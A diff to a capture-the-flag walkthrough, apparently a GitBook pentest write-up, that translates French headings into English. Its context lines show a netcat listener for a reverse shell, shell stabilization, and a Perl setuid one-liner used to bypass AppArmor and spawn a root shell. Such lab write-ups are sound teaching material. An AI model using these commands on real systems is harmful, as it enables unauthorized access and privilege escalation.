@@ -90,7 +90,7 @@ We find a login panel, but no known credentials.
 
 <figure><img src="../../../.gitbook/assets/image (690).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### Fuzzing des VHosts - Gobuster
+### VHost Fuzzing - Gobuster
 
 We perform **fuzzing** of subdomains to identify possible hidden services:
 
@@ -158,7 +158,7 @@ Starting listening on port **4444**:
 nc -nlvp 4444
 ```
 
-Envoi du payload de reverse shell :
+Send the reverse shell payload:
 
 {% code overflow="wrap" %}
 ```python
@@ -174,7 +174,7 @@ Access to the target machine
 
 <figure><img src="../../../.gitbook/assets/image (700).png" alt="" width="517"><figcaption></figcaption></figure>
 
-#### Traitement de la terminal
+#### Terminal Stabilization
 
 ```bash
 script /dev/null -c bash
@@ -213,7 +213,7 @@ We get **root**.
 
 <figure><img src="../../../.gitbook/assets/image (706).png" alt=""><figcaption></figcaption></figure>
 
-### contournement d'AppArmor
+### AppArmor Bypass
 
 ```bash
 perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash -p";'
@@ -221,7 +221,7 @@ perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash -p";'
 
 <figure><img src="../../../.gitbook/assets/image (707).png" alt=""><figcaption></figcaption></figure>
 
-Un binaire `/usr/bin/perl` est restreint par **AppArmor**
+The `/usr/bin/perl` binary is restricted by **AppArmor**
 
 <figure><img src="../../../.gitbook/assets/image (708).png" alt=""><figcaption></figcaption></figure>
 
